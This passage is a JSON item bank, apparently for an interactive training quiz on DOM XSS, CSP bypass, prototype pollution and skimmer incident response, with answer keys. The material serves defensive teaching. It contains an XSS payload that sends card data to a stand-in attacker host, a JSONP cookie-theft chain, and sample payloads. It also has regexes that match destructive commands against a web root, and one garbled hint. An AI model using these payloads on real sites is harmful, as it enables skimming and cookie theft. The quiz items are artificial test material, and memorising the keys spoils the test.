class, wrong owner, wrong score."}], "kind": "qcm"}}, {"id": "X03", "theme": "Detection & Testing", "kind": "logviewer", "multi": true, "title": "Three rows that survive scrutiny", "scenario": {"summary": "Noisy telemetry, one missing server row, three rows that prove a victim session", "prose": "Payment-brand legal asks for the minimum evidence set showing a real victim session was exploited \u2014 not the researcher traffic, not the crawler. Browser telemetry, proxy rows and a CSP report endpoint (in report-only mode) are available. Note what is missing on purpose: there is no server-side row for the exploit delivery, because the fragment never reaches the server. That absence is itself part of the picture.", "artefacts": [{"label": "ARTEFACT 1 \u2014 combined telemetry (session-keyed)", "kind": "log", "content": "10:04:11 GET /promo#<svg onload=fetch('hxxps://evil[.]example/j?d='+cc.value)> session=W-55102 client=192[.]0[.]2[.]44\n10:04:12 csp-report: {'violated':'script-src-report-only','source':'inline'} session=W-55102\n10:04:13 POST hxxps://evil[.]example/j body=d=4111...;session=W-55102 client=192[.]0[.]2[.]44\n10:07:33 GET /promo#<svg onload=alert(1)> session=W-DEV1 client=10[.]0[.]4[.]8\n10:07:59 GET /promo 200 client=66[.]249[.]66[.]1 (crawler)\n10:09:02 GET /promo#<img src=x onerror=alert(1)> session=W-DEV1 client=10[.]0[.]4[.]8"}, {"label": "ARTEFACT 2 \u2014 what is missing and why", "kind": "prose", "content": "No server access-log row contains the payload. Delivery rode in the URL fragment, which browsers strip before sending. Expect this absence; do not treat it as absence of attack."}]}, "question": "Select the three rows that together prove a real victim session was exploited.", "hint": "Session correlation decides it: one victim session, delivery, an in-mode CSP event, and a matching outbound beacon. Office IPs and crawlers are noise.", "explain": {"why": "Session W-55102 links the fragment delivery (row 1), the CSP report-only event (row 2, same session, proving the payload reached script context), and the outbound beacon (row 3, same session). Rows 4 and 6 are a developer testing from the office IP (benign, session W-DEV1), row 5 is a crawler fetch with no session.", "study": "Build evidence chains keyed by session and time, and always note the fragment's expected absence from server logs."}, "widget": {"rows": [{"line": "10:04:11 GET /promo#<svg onload=fetch('hxxps://evil[.]example/j?d='+cc.value)> session=W-55102 client=192[.]0[.]2[.]44", "evidence": true, "why": "Delivery to the victim session.", "shortLine": "10:04:11 GET /promo#<svg onload=fetch(exil)> W-55102"}, {"line": "10:04:12 csp-report: {'violated':'script-src-report-only','source':'inline'} session=W-55102", "evidence": true, "why": "Same session: payload reached script context; report-only mode does not block.", "shortLine": "10:04:12 csp-report inline W-55102"}, {"line": "10:04:13 POST hxxps://evil[.]example/j body=d=4111...;session=W-55102 client=192[.]0[.]2[.]44", "evidence": true, "why": "Same session: the matching outbound beacon with field data.", "shortLine": "10:04:13 POST evil[.]example/j W-55102"}, {"line": "10:07:33 GET /promo#<svg onload=alert(1)> session=W-DEV1 client=10[.]0[.]4[.]8", "evidence": false, "why": "Developer testing from the office IP, different session.", "shortLine": "10:07:33 GET /promo#<svg alert> W-DEV1 (dev)"}, {"line": "10:07:59 GET /promo 200 client=66[.]249[.]66[.]1 (crawler)", "evidence": false, "why": "Crawler fetch, no session, no payload.", "shortLine": "10:07:59 GET /promo (crawler)"}, {"line": "10:09:02 GET /promo#<img src=x onerror=alert(1)> session=W-DEV1 client=10[.]0[.]4[.]8", "evidence": false, "why": "Same developer session; benign owner.", "shortLine": "10:09:02 GET /promo#<img alert> W-DEV1 (dev)"}], "kind": "logviewer"}}, {"id": "X04", "theme": "Attacks & Payloads", "kind": "order", "multi": true, "title": "Order the prototype pollution chain", "scenario": {"summary": "Five stages from query parameters to every visitor executing a payload", "prose": "A research report claims the marketing site can be made to execute payloads for every visitor using only a link. The chain uses a deep-merge utility and a template gadget. Order the five stages.", "artefacts": [{"label": "ARTEFACT 1 \u2014 vulnerable pattern", "kind": "code", "content": "// stage A\nconst opts = deepMerge(DEFAULTS, readOptsFromUrl(location.search));\n// stage B (inside deepMerge, if key is __proto__)\ntarget[key] = source[key];   // writes onto Object.prototype\n// stage C\nconst img = new Image(); img.src = opts.imgSrc; img.onerror = opts.imgErr;\n// or: banner.innerHTML = tpl(opts);\n// stage D: the polluted default now reaches the HTML gadget\n// stage E: payload runs for every visitor of pages using the gadget"}]}, "question": "Order the five stages from first to last.", "hint": "The chain starts with a link carrying __proto__ keys and ends with every visitor executing the payload.", "explain": {"why": "First the crafted link carries __proto__ keys in the query (a source). The deep-merge utility writes them onto Object.prototype (the pollution primitive). Any later object without its own imgSrc/imgErr now inherits the polluted values. The template gadget feeds those defaults into the HTML sink, and the payload executes for every visitor \u2014 which is what makes this class worse than a single-page DOM XSS.", "study": "Prototype pollution turns one link into site-wide impact when a gadget reaches a sink. Audit deep merges and gadget defaults."}, "widget": {"note": "First stage at the top.", "items": [{"t": "The crafted link carries __proto__ keys in the query string"}, {"t": "The deep-merge utility writes them onto Object.prototype"}, {"t": "Objects without own imgSrc / imgErr inherit the polluted values"}, {"t": "The template gadget feeds polluted defaults into the HTML sink"}, {"t": "The payload executes for every visitor of affected pages"}], "why": ["Stage 1: the link is the delivery.", "Stage 2: the merge writes to Object.prototype \u2014 the pollution.", "Stage 3: inheritance now returns attacker values.", "Stage 4: the gadget hands polluted defaults to the sink.", "Stage 5: execution at scale, for every visitor."], "whyWrong": ["This stage belongs earlier in the chain.", "This stage belongs earlier in the chain.", "This stage belongs later in the chain.", "This stage belongs later in the chain.", "This stage belongs later in the chain."], "kind": "order"}}, {"id": "X05", "theme": "Prevention & Secure Coding", "kind": "qcm", "multi": false, "title": "The CSP that the JSONP endpoint defeats", "scenario": {"summary": "Allow-listed CDN with a JSONP gadget: which closure survives?", "prose": "Current CSP: script-src 'self' cdn[.]example. cdn[.]example hosts /api/user?callback=NAME, a JSONP endpoint that wraps any callback name in script. An attacker needs only one script tag pointing at that endpoint with a chosen callback; the CSP allows the origin, so the browser runs it. The team proposes: (1) keep the CSP, add more hosts; (2) remove the JSONP endpoint (migrate callers to same-origin JSON), drop host allow-lists from script-src, and move to nonce + strict-dynamic; (3) add 'unsafe-inline' to make inline protection explicit; (4) flip the CSP to report-only to watch bypasses. The framework bundle genuinely must load from the CDN during the migration week."}, "question": "Which proposal closes the hole and still ships the migration week?", "hint": "The widely used 'just add a CSP' best practice is the wrong answer while a bypassable origin stays allow-listed.", "explain": {"why": "Only removing the JSONP gadget and the host allow-list (with nonce + strict-dynamic) closes the bypass. Report-only observes the bypass instead of stopping it; unsafe-inline widens the hole; adding hosts keeps allow-listing the origin that hosts the gadget. For the migration week, the widget bundle moves behind the nonce \u2014 strict-dynamic lets it load helpers without re-allow-listing the host.", "study": "Every allow-listed script host is an attack surface. strict-dynamic exists precisely to avoid host allow-lists."}, "widget": {"options": [{"t": "Retire the JSONP endpoint; nonce + strict-dynamic; drop host allow-lists", "correct": true, "why": "Removes the gadget and the reusable origin; strict-dynamic carries the migration week."}, {"t": "Keep the CSP and allow-list more trusted script hosts next to the CDN host", "correct": false, "why": "Adds attack surface; cdn[.]example with the JSONP gadget stays allowed \u2014 the bypass survives untouched."}, {"t": "Add 'unsafe-inline' to the script-src of the same policy", "correct": false, "why": "Explicitly reopens inline execution \u2014 the opposite of closure."}, {"t": "Flip the same policy to report-only mode for the quarter", "correct": false, "why": "Reasonable as a first monitoring step, but it blocks nothing: the bypass keeps working all quarter."}], "kind": "qcm"}}, {"id": "X06", "theme": "Attacks & Payloads", "kind": "match", "multi": true, "title": "Exotic technique to its control", "scenario": {"summary": "Four exotic techniques and the one control that answers each", "prose": "", "artefacts": [{"label": "ARTEFACT 1 \u2014 threats reviewed at the AppSec guild", "kind": "prose", "content": "mXSS bypassing a regex-based sanitiser; DOM clobbering via named properties; wildcard postMessage handlers; JSONP gadgets on allow-listed hosts."}]}, "question": "Match every technique with its primary control.", "hint": "One control per technique: re-parse aware sanitising, named-property locking, sender validation, or retiring the gadget class entirely.", "explain": {"why": "mXSS needs parser-aware sanitising (re-sanitise after setting, or Trusted Types); clobbering is answered by freezing named properties plus Trusted Types; wildcard postMessage by strict origin allow-lists with schema validation; JSONP gadgets by retiring the endpoint class \u2014 there is no safe callback filter that survives every context.", "study": "Each of these techniques defeats the obvious first fix. Learn the second-order control."}, "widget": {"left": [{"t": "mXSS (mutation after sanitising)"}, {"t": "DOM clobbering"}, {"t": "Wildcard postMessage handlers"}, {"t": "JSONP gadgets on allowed hosts"}], "right": [{"t": "Trusted Types or re-parse-and-resanitise at the sink", "why": "Mutation is caught only by re-parsing or by types the parser cannot forge."}, {"t": "Freeze named properties; adopt Trusted Types", "why": "Locks the global namespace the technique abuses."}, {"t": "Strict e.origin allow-list plus schema validation", "why": "Untrusted senders never reach the sink."}, {"t": "Retire JSONP; serve same-origin authenticated JSON", "why": "The gadget class itself is the vulnerability."}], "kind": "match"}}, {"id": "X07", "theme": "Response & Governance", "kind": "terminal", "multi": true, "title": "Preserve the web root without touching it", "scenario": {"summary": "Live incident: archive the tree read-only, or destroy the evidence", "prose": "Skimmer code is confirmed inside the live web root /var/www/current. Legal requires a preserved copy that survives scrutiny; the CISO's instruction is absolute: nothing on that server may change. You have one shell, as the on-call admin, and you are authorised. The evidence store is under /tmp/evidence.", "artefacts": [{"label": "ARTEFACT 1 \u2014 constraints from legal", "kind": "prose", "content": "The copy must be a read-only capture of /var/www/current as it stands now. Any write into /var/www (including redeploys, checkouts, permission changes or deletions) destroys the evidence chain."}]}, "question": "Preserve the web root, changing nothing on the server.", "hint": "The business goal decides the command: read the tree, write the copy somewhere outside it. Two plausible commands live in your head; one of them ends the evidence chain.", "explain": {"why": "tar czf /tmp/evidence/www-20261129.tar.gz /var/www/current (or cp -a /var/www/current /tmp/evidence/www) reads the tree and writes only outside it. rm, git checkout/restore/clean, rsync --delete or any redirect into /var/www destroys exactly what legal needs \u2014 even a 'quick cleanup before archiving' is evidence destruction.", "study": "In live incidents the first command is preservation. Order matters: capture before you clean, and write only outside the evidence."}, "perExSeconds": 360, "widget": {"prompt": "oncall@prod-web:~$", "envShort": "production web server (authorised, live incident)", "env": "Bash as on-call admin, sudo available. Tools: tar, cp. Live web root: /var/www/current. Evidence store: /tmp/evidence.", "intentHint": "Goal: preserve the web root so evidence survives review. Nothing on the server may change \u2014 that is a business and legal constraint, not a style preference.", "output": "tar: Removing leading '/' from member names\n/var/www/current captured \u2192 /tmp/evidence/www-20261129.tar.gz\n(live tree untouched: read-only capture, checksums logged)", "simPartial": "(the command ran, but the destination or the source is wrong for the legal requirement \u2014 press Check to compare)", "canonical": "tar czf /tmp/evidence/www-20261129.tar.gz /var/www/current", "parts": [{"label": "action: read-only capture (tar c... or cp -a)", "m": "regex", "v": "^\\s*(tar\\s+-?c|cp\\s+-a)", "flags": "", "why": "Create an archive or a copy without modifying the source.", "bad": {"m": "regex", "v": "^(tar\\s+-?[uxd]|mv\\s|rm\\s)"}, "whyBad": "Extracting, moving or deleting changes the tree you were told to preserve."}, {"label": "source: /var/www/current (the live web root)", "m": "regex", "v": "/var/www/current", "flags": "", "why": "The tree legal named as the evidence."}, {"label": "destination: under /tmp/evidence (outside the web root)", "m": "regex", "v": "/tmp/evidence", "flags": "", "why": "Evidence writes go to the evidence store only.", "bad": {"m": "regex", "v": ">\\s*/var/www|/var/www/\\S*\\.tar|cp\\s+-a\\S*\\s+\\S+\\s+/var/www"}, "whyBad": "Your command writes into the live web root \u2014 the one place legal said must not change."}, {"label": "no state-changing operation on the web root", "m": "notregex", "v": "rm\\s+-rf?\\s+/var/www|git\\s+(checkout|restore|clean|reset)|rsync[^|]*--delete|chmod|chown|>\\s*/var/www", "flags": "", "why": "Read everything, write nothing into /var/www.", "bad": {"m": "regex", "v": "rm\\s+-rf?\\s+/var/www|git\\s+(checkout|restore|clean|reset)|rsync[^|]*--delete|chmod|chown|>\\s*/var/www"}, "whyBad": "This operation destroys or alters the evidence the incident depends on."}], "nearMiss": [{"re": "^\\s*tar\\s+-?c\\S*\\s+/var/www", "flags": "", "warn": "You archived into the web root itself: the capture must be written under /tmp/evidence, never into the tree being captured."}], "destructive": [{"re": "rm\\s+-rf?\\s+/var/www", "flags": "i", "msg": "This deletes the live web root: the evidence chain would end here and the site would go down."}, {"re": "git\\s+(checkout|restore|clean|reset)", "flags": "i", "msg": "A git checkout/restore/clean would overwrite the injected files \u2014 destroying the exact artefacts legal needs."}, {"re": "rsync[^|]*--delete", "flags": "i", "msg": "rsync --delete would synchronise the live tree away."}, {"re": ">\\s*/var/www", "flags": "i", "msg": "A redirect into the web root overwrites evidence in place."}], "partsDoc": [{"k": "tar czf", "v": "create (c) a gzip (z) archive written to file (f) \u2014 reads the source, never modifies it"}, {"k": "/tmp/evidence/www-20261129.tar.gz", "v": "the archive lands in the evidence store, outside the web root"}, {"k": "/var/www/current", "v": "the live web root, captured as it stands"}, {"k": "order matters", "v": "capture before any cleanup \u2014 the destructive alternatives (rm, git checkout, redirects into /var/www) end the evidence chain"}], "kind": "terminal"}}, {"id": "X08", "theme": "Response & Governance", "kind": "order", "multi": true, "title": "Sequence remediation under real constraints", "scenario": {"summary": "Release freeze Friday, campaign Monday: order the four moves", "prose": "The checkout DOM XSS is confirmed. Constraints: release freeze from Friday 18:00, a marketing campaign launches Monday 06:00, the vulnerable widget is third-party, and legal holds the evidence copy. The CISO wants the four moves in execution order \u2014 not a wishlist, a sequence that respects the freeze and the campaign.", "artefacts": [{"label": "ARTEFACT 1 \u2014 calendar", "kind": "prose", "content": "Thu: freeze begins 18:00. Fri\u2013Sun: freeze. Mon 06:00: campaign. Hotfix exception path exists with CAB approval (2h notice)."}, {"label": "ARTEFACT 2 \u2014 candidate moves", "kind": "prose", "content": "M1: feature-flag the vulnerable widget path off.\nM2: preserve evidence and notify the vendor with severity, referencing the legal copy.\nM3: build and test the sink fix plus CSP report-only over the weekend.\nM4: deploy the fix with CAB exception before Monday 06:00 and enforce CSP on checkout."}]}, "question": "Order the four moves from first to last.", "hint": "Containment precedes paperwork; paperwork precedes the build; the build precedes the pre-campaign deploy.", "explain": {"why": "M1 first (contain immediately, before the freeze matters). M2 second (evidence and vendor notice while the trail is fresh). M3 over the weekend (the freeze allows building, not deploying). M4 last (deploy under CAB exception before Monday 06:00 so the campaign launches clean). Deploying during the freeze without CAB, or building before containment, both break the sequence.", "study": "Remediation sequencing under constraints: contain, evidence, build, deploy \u2014 with the calendar driving exceptions."}, "widget": {"note": "First move at the top.", "items": [{"t": "M1 \u2014 feature-flag the vulnerable widget path off"}, {"t": "M2 \u2014 preserve evidence, notify vendor with severity"}, {"t": "M3 \u2014 build and test the fix plus CSP report-only"}, {"t": "M4 \u2014 deploy under CAB exception before Monday 06:00"}], "why": ["M1: containment first, always.", "M2: evidence while fresh, vendor needs severity to react.", "M3: the freeze allows building, not shipping.", "M4: pre-campaign deploy, CAB exception prepared in advance."], "whyWrong": ["This move belongs later in the sequence.", "This move belongs later in the sequence.", "This move belongs earlier in the sequence.", "This move belongs earlier in the sequence."], "kind": "order"}}, {"id": "X09", "theme": "Prevention & Secure Coding", "kind": "qcm", "multi": false, "title": "Trusted Types without breaking the site", "scenario": {"summary": "47 legacy sinks, 3 confirmed dangerous: pick the rollout", "prose": "Audit result: 47 innerHTML call sites. Three are confirmed dangerous; 44 were reviewed and considered safe today. The platform team wants Trusted Types enforced sitewide. Constraints: two legacy widgets build TrustedHTML-unaware markup, and the public site must not break. Proposals: (1) enforce immediately and fix breakage from user reports; (2) ship require-trusted-types-for 'script' in report-only with a named policy, migrate the 47 sites to policies, then enforce; (3) skip Trusted Types, keep WAF blocking; (4) enforce Trusted Types only on the admin subdomain."}, "question": "Which rollout is correct?", "hint": "Enforcement before migration is how you find the 44 'safe' sinks the hard way.", "explain": {"why": "Report-only with a named policy surfaces every violating sink in real traffic, migration fixes them deliberately, then enforcement locks the win. Immediate enforcement breaks the two legacy widgets and hides the damage in user reports; WAF-only cannot see fragments; admin-only enforcement leaves the public pages \u2014 the attacker's real target \u2014 unprotected.", "study": "Trusted Types rollouts are staged: report-only, migrate, enforce. The reports are the roadmap."}, "widget": {"options": [{"t": "Report-only with a named policy, migrate all sinks, then enforce", "correct": true, "why": "Surfaces violations in production traffic and fixes them before enforcement."}, {"t": "Enforce immediately and fix whatever breaks from user reports", "correct": false, "why": "Breaks the legacy widgets and turns users into your monitoring."}, {"t": "Skip Trusted Types entirely and keep WAF blocking in place", "correct": false, "why": "Defensible if all sinks were proven safe \u2014 but three are confirmed dangerous, and the WAF never sees fragments."}, {"t": "Enforce Trusted Types only on the internal admin subdomain", "correct": false, "why": "Partial scope: public pages stay sink-vulnerable, which is where attacks land."}], "kind": "qcm"}}, {"id": "X10", "theme": "Sources & Sinks", "kind": "steps", "multi": true, "title": "Red chain, blue earliest catch", "scenario": {"summary": "One dashboard, two questions: the authorised chain and the earliest reliable detection", "prose": "An internal dashboard (test tenant, authorised engagement) renders messages from its parent with panel.innerHTML = e.data.html and no origin check. The SSO domain hosts a JSONP endpoint. Red may chain these against the test tenant only; blue must name the earliest reliable detection that exists today.", "artefacts": [{"label": "ARTEFACT 1 \u2014 dashboard handler", "kind": "code", "content": "window.addEventListener('message', function (e) {\n  panel.innerHTML = e.data.html;   // no origin check\n});"}, {"label": "ARTEFACT 2 \u2014 estate notes", "kind": "prose", "content": "- SSO domain hosts /auth/userinfo?callback=NAME (JSONP)\n- CSP: none yet\n- SAST taint rules: drafted, not yet merged\n- Test tenant: authorised for the engagement"}]}, "question": "Answer the red step and the blue step.", "hint": "Red: the chain has two stages \u2014 message delivery, then cookie\u79bb\u5f00 via the allowed host. Blue: which control existed before this engagement?", "explain": {"why": "Red: a crafted message through the wildcard handler injects markup; the payload then loads the SSO JSONP endpoint with a chosen callback to exfiltrate the test account's cookie to the engagement collector \u2014 fully inside scope. Blue: the earliest reliable detection available today is the drafted SAST taint rule (untrusted message data reaching innerHTML at review time); CSP report-only is not deployed yet, and post-deploy DAST finds it later than SAST.", "study": "Chains multiply impact: one sink plus one allowed script host equals full exfiltration. SAST taint rules catch chains before they ship."}, "widget": {"phases": [{"type": "choice", "persp": "red", "prompt": "RED VIEW \u2014 which chain is correct and inside scope?", "options": [{"t": "Crafted message \u2192 innerHTML sink \u2192 SSO JSONP callback \u2192 test cookie to the engagement collector", "correct": true, "why": "Two-stage chain, test tenant only, contained collector: correct and authorised."}, {"t": "Mass-message production users and measure how many execute the payload", "correct": false, "why": "Production users are out of scope, always."}, {"t": "Only report the handler without demonstrating the chain", "correct": false, "why": "The chain is the impact; a partial report under-sells severity."}]}, {"type": "choice", "persp": "blue", "prompt": "BLUE VIEW \u2014 earliest reliable detection that exists today?", "options": [{"t": "The drafted SAST taint rule: message data reaching innerHTML at review time", "correct": true, "why": "Exists (drafted) and catches the chain before deployment."}, {"t": "CSP violation reports from the checkout", "correct": false, "why": "No CSP is deployed yet \u2014 there are no reports to read."}, {"t": "The WAF blocking the payload", "correct": false, "why": "Message payloads never traverse the WAF."}]}], "kind": "steps"}}, {"id": "X11", "theme": "Attacks & Payloads", "kind": "qcm", "multi": true, "title": "Select every true statement", "scenario": {"summary": "Six statements about sanitisers, Trusted Types and limits", "prose": "Security-champion training ends with a claims check. Some statements are true, some are plausible-sounding myths. Select every true statement.", "artefacts": [{"label": "ARTEFACT 1 \u2014 the six claims", "kind": "prose", "content": "1. Sanitiser output can still mutate into executable markup when it is re-parsed by innerHTML (mXSS).\n2. With Trusted Types enforced, assigning a plain string to innerHTML throws unless a policy creates a TrustedHTML.\n3. textContent is dangerous because the browser runs its text as script.\n4. An httpOnly cookie prevents XSS payloads from executing.\n5. URL-encoding all user input before innerHTML fully prevents mutation XSS.\n6. A nonce-based script-src with strict-dynamic blocks attacker-injected inline script tags, as long as no allow-listed host hosts a script gadget."}]}, "question": "Select all statements that are true.", "hint": "Two claims describe real protections, one describes a real bypass, and three are popular myths.", "explain": {"why": "True: 1, 2 and 6. Myths: 3 (textContent never executes), 4 (httpOnly only hides the cookie from the payload; the script still runs), 5 (URL-encoding is the wrong context for an HTML sink and can be double-decoded).", "study": "Claim-check these six against the OWASP cheat sheets; each myth maps to a real misconception you will meet in review comments."}, "widget": {"options": [{"t": "1. Sanitiser output can mutate into live markup on re-parse (mXSS)", "correct": true, "why": "True: mutation happens after sanitising, at the parser."}, {"t": "2. Trusted Types makes plain-string innerHTML assignments throw", "correct": true, "why": "True: that is the design \u2014 writes need a TrustedHTML from a policy."}, {"t": "3. textContent is dangerous because the browser runs its text", "correct": false, "why": "False: textContent is never parsed or executed \u2014 it is the safe API."}, {"t": "4. httpOnly cookies prevent XSS payloads from executing at all", "correct": false, "why": "False: httpOnly only hides cookies from the payload; the script still runs and can keylog, deface or exfiltrate other data."}, {"t": "5. URL-encoding all input before innerHTML prevents mutation XSS", "correct": false, "why": "False: wrong context for an HTML sink, and entities can be double-decoded; mXSS needs parser-aware answers."}, {"t": "6. nonce + strict-dynamic blocks attacker-injected inline script tags", "correct": true, "why": "True with the caveat: allow-listed hosts with script gadgets (like JSONP) reopen it."}], "kind": "qcm"}}, {"id": "X12", "theme": "Response & Governance", "kind": "qcm", "multi": false, "title": "Accept the cost", "scenario": {"summary": "Black Friday in 36 hours: the correct move costs money", "prose": "The skimmer is confirmed live on the checkout of your highest-revenue site; Black Friday starts in 36 hours. The widget vendor is unreachable until Monday. The CFO says every checkout-hour matters. Options: (1) keep checkout running, add client-side integrity monitoring, wait for the vendor; (2) disable the checkout widget, route to a manual backup flow, accept hours of degraded conversion while the widget is rebuilt without the sink; (3) deploy a WAF rule blocking '<script' and 'onerror' at the edge; (4) publish a full breach announcement immediately, before containment.", "artefacts": [{"label": "ARTEFACT 1 \u2014 impact estimates", "kind": "prose", "content": "Backup manual flow: functional, 30-40% slower, needs staff on-call.\nIntegrity monitoring: detects skimming, does not prevent it.\nWAF rule: matches nothing (fragments never arrive).\nPublic announcement before containment: legal exposure plus panic."}]}, "question": "Which option is correct, and what cost do you accept with it?", "hint": "One option protects customers and costs real money. The other options either protect nobody or act out of order.", "explain": {"why": "Option 2 is correct and its cost is real: degraded conversion and overtime staff, accepted explicitly. Option 1 protects nobody \u2014 monitoring without prevention keeps skimming while you watch. Option 3 matches nothing, because fragment payloads never reach the edge. Option 4 acts before containment and creates legal exposure without helping customers.", "study": "Senior decisions name their cost. Protecting customers first is the position that survives the post-mortem."}, "widget": {"options": [{"t": "Disable the widget, route to the backup flow, accept the conversion cost", "correct": true, "why": "Correct: customers stop being skimmed today; the accepted cost is degraded conversion and staff hours."}, {"t": "Keep checkout running with integrity monitoring until the vendor replies", "correct": false, "why": "Sounds prudent and data-driven, but monitoring without prevention keeps skimming every customer until Monday."}, {"t": "Deploy the edge rule that blocks script tags and onerror handlers", "correct": false, "why": "Widely tried, structurally useless here: fragment payloads never reach the edge, so the rule matches nothing."}, {"t": "Announce the breach fully and publicly before containment work", "correct": false, "why": "Out of order: containment first, then notification \u2014 announcing early protects no one and raises legal exposure."}], "kind": "qcm"}}, {"id": "X13", "theme": "Response & Governance", "kind": "fill", "multi": true, "title": "The executive summary, four blanks", "scenario": {"summary": "Draft executive summary for the skimmer incident", "prose": "", "artefacts": [{"label": "ARTEFACT 1 \u2014 draft summary (INC-3088, for the board)", "kind": "prose", "content": "The attacker stored nothing on our servers. The payload arrived in the URL {} on a shared link, was read by our {} code, and written into the page through a {}. Server logs show nothing, because browsers never send the fragment. Long-term controls: adopt {} for safe DOM writing and enforce a strict CSP."}]}, "question": "Fill all four blanks of the executive summary.", "hint": "Four slots: the delivery channel, the code origin, the write-out point, and the browser-enforced safe-write regime.", "explain": {"why": "Delivery rode in the fragment, the reading code is the third-party widget, the write-out is the innerHTML sink, and the long-term regime is Trusted Types \u2014 with the strict CSP as its companion control.", "study": "Executive summaries must carry the whole story in one paragraph: delivery, component, sink, controls."}, "widget": {"text": "The attacker stored nothing on our servers. The payload arrived in the URL {} on a shared link, was read by our {} code, and written into the page through a {}. Server logs show nothing, because browsers never send the fragment. Long-term controls: adopt {} for safe DOM writing and enforce a strict CSP.", "blanks": ["fragment", "third-party widget", "innerHTML", "Trusted Types"], "bank": ["fragment", "third-party widget", "innerHTML", "Trusted Types", "firewall", "database", "WAF"], "why": ["Blank 1: the fragment is the delivery channel.", "Blank 2: the reading code is the vendor widget.", "Blank 3: the innerHTML sink wrote the payload.", "Blank 4: Trusted Types is the safe-write regime."], "whyWrong": ["That term does not complete this sentence correctly.", "That term does not complete this sentence correctly.", "That term does not complete this sentence correctly.", "That term does not complete this sentence correctly."], "kind": "fill"}}, {"id": "X14", "theme": "Detection & Testing", "kind": "terminal", "multi": true, "title": "Build the sink inventory from the evidence copy", "scenario": {"summary": "Deduplicated inventory, evidence source only, output outside the web root", "prose": "Legal continues the review begun this morning. From the preserved copy only, produce a deduplicated inventory of every line containing innerHTML or document.write, with line numbers, saved under /tmp/evidence. The live server remains untouchable; the inventory file must not land anywhere near it.", "artefacts": [{"label": "ARTEFACT 1 \u2014 environment", "kind": "prose", "content": "Evidence copy: /tmp/evidence/www (created this morning). Live web root: /var/www/current (untouchable). Tools: grep, sort, uniq. Shell on the forensics workstation."}]}, "question": "Build the inventory: recursive, both sinks, deduplicated, saved under /tmp/evidence.", "hint": "The legal goal hides four requirements: the right source, both sinks, dedup, and a safe output path \u2014 plus the flags that make it readable.", "explain": {"why": "grep -rnE \"innerHTML|document\\.write\" /tmp/evidence/www | sort -u > /tmp/evidence/sinks.txt reads only the preserved copy, covers both sink classes with a parsed alternation, deduplicates, and writes outside the web root. Scanning the live path contaminates evidence; writing the report into the web root alters it; missing -E turns the pipe literal.", "study": "Evidence pipelines: name the source of truth, never touch the original, and stage outputs outside the captured tree."}, "perExSeconds": 420, "widget": {"prompt": "analyst@forensics:~$", "envShort": "forensics workstation (authorised)", "env": "Evidence copy /tmp/evidence/www. Live web root /var/www/current \u2014 untouchable. Tools: grep, sort, uniq.", "intentHint": "Goal: an inventory that survives scrutiny. Source of truth is the evidence copy; the output must be saved under /tmp/evidence; the live server must not even be read unnecessarily.", "output": "/tmp/evidence/www/js/cart.js:88:  el.innerHTML = tpl(user);\n/tmp/evidence/www/js/cart.js:102:  document.write(trackImg);\n/tmp/evidence/www/js/promo.js:17:  panel.innerHTML = cfg;\n... (14 unique lines) \u2192 saved to /tmp/evidence/sinks.txt", "simPartial": "(the pipeline ran, but the source, sinks, dedup or output path do not meet the legal goal \u2014 press Check to compare)", "canonical": "grep -r -n -E \"innerHTML|document\\.write\" /tmp/evidence/www | sort -u > /tmp/evidence/sinks.txt", "parts": [{"label": "tool: grep (or rg)", "m": "regex", "v": "^(grep|rg)(\\s|$)", "flags": "", "why": "The installed search tool drives the pipeline."}, {"label": "recursive flag: -r", "m": "flag", "v": "-r", "why": "The copy is a directory tree, not one file.", "bad": {"m": "flag", "v": "-l"}, "whyBad": "-l prints file names only \u2014 no lines, no line numbers, no inventory."}, {"label": "pattern: both sinks (innerhtml AND document.write)", "m": "patternall", "v": ["innerhtml", "document.write"], "why": "The inventory covers both sink classes in one pass."}, {"label": "alternation parsed as regex (-E, rg, or escaped pipes)", "m": "or", "v": [{"m": "flag", "v": "-E"}, {"m": "tool", "v": "rg"}, {"m": "regex", "v": "\\\\\\|", "flags": ""}], "why": "The pipe in the pattern must be a regex alternation, not a literal.", "bad": {"m": "or", "v": [{"m": "regex", "v": "\"[^\"]*\\|", "flags": ""}, {"m": "regex", "v": "'[^']*\\|", "flags": ""}]}, "whyBad": "Your pattern uses a pipe alternation without -E and without escaped pipes, so plain grep searches for the literal text 'innerHTML|document.write' and finds nothing."}, {"label": "source: the evidence copy /tmp/evidence/www", "m": "regex", "v": "/tmp/evidence/www", "flags": "", "why": "The preserved copy is the only legal source of truth.", "bad": {"m": "regex", "v": "/var/www"}, "whyBad": "You scanned the LIVE web root: in a real incident that touches the evidence and can contaminate it."}, {"label": "pipeline: deduplicate (sort -u or sort | uniq)", "m": "regex", "v": "\\|\\s*(sort|uniq)|uniq", "flags": "", "why": "Deduplicated, as legal asked."}, {"label": "output: saved under /tmp/evidence", "m": "regex", "v": ">\\s*/tmp/evidence", "flags": "", "why": "The report lands in the evidence store.", "bad": {"m": "regex", "v": ">\\s*/var/www"}, "whyBad": "Writing the inventory into the live web root alters the very tree under review."}], "nearMiss": [{"re": "\\s-l\\b", "flags": "", "warn": "-l prints only file names; legal asked for an inventory of lines with line numbers."}, {"re": "^\\s*grep\\s+(-r\\s+-E|-rE)\\s", "flags": "", "warn": "Without the -n flag the inventory loses its line numbers \u2014 legal asked for line numbers."}], "destructive": [{"re": ">\\s*/var/www", "flags": "i", "msg": "That redirect writes into the live web root \u2014 the evidence tree would be modified in place."}], "partsDoc": [{"k": "grep -r -n -E", "v": "recursive (-r), with line numbers (-n), extended regex (-E) so the pipe alternates the two sink names"}, {"k": "\"innerHTML|document\\.write\"", "v": "both sink classes in one pass"}, {"k": "/tmp/evidence/www", "v": "source of truth: the preserved copy, never the live tree"}, {"k": "| sort -u", "v": "deduplicate the inventory"}, {"k": "> /tmp/evidence/sinks.txt", "v": "output staged in the evidence store, outside any live path"}], "kind": "terminal"}}, {"id": "X15", "theme": "Attacks & Payloads", "kind": "steps", "multi": true, "title": "Why the custom sanitiser fails", "scenario": {"summary": "A regex sanitiser, one payload, one correct reason", "prose": "The team shipped a custom sanitiser: it removes '<script>...<\/script>' with a regex, then assigns the result to the comment panel via innerHTML. A researcher's payload '<<img src=x onerror=alert(1)>' passed the sanitiser and executed. Two artefacts below show the sanitiser and the render path.", "artefacts": [{"label": "ARTEFACT 1 \u2014 sanitize.js", "kind": "code", "content": "function sanitize(s) {\n  return s.replace(/<script>[\\s\\S]*?<\\/script>/gi, \"\");\n}"}, {"label": "ARTEFACT 2 \u2014 render path", "kind": "code", "content": "panel.innerHTML = sanitize(location.hash.slice(1));\n// payload used in the report:\n// <<img src=x onerror=alert(1)>  \u2192 executes"}]}, "question": "First click the line that creates the bypass, then 